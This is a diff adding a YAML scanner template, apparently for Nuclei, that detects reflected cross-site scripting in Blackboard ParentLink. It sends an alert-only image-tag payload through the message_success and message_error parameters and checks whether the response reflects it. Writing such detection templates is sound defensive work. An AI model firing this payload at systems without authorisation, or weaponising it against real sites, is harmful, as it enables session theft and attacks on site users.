@@ -1,0 +1,29 @@
+id: parentlink-xss
+info:
+  name: Blackboard - Cross-Site Scripting
+  severity: high
+  tags:
+  - blackboard
+  - parentlink
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/main/blank?message_success=%3Cimg%20src%3Dc%20onerror%3Dalert(8675309)%3E'
+  - '{{BaseURL}}/main/blank?message_error=%3Cimg%20src%3Dc%20onerror%3Dalert(8675309)%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <img src=c onerror=alert(8675309)>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
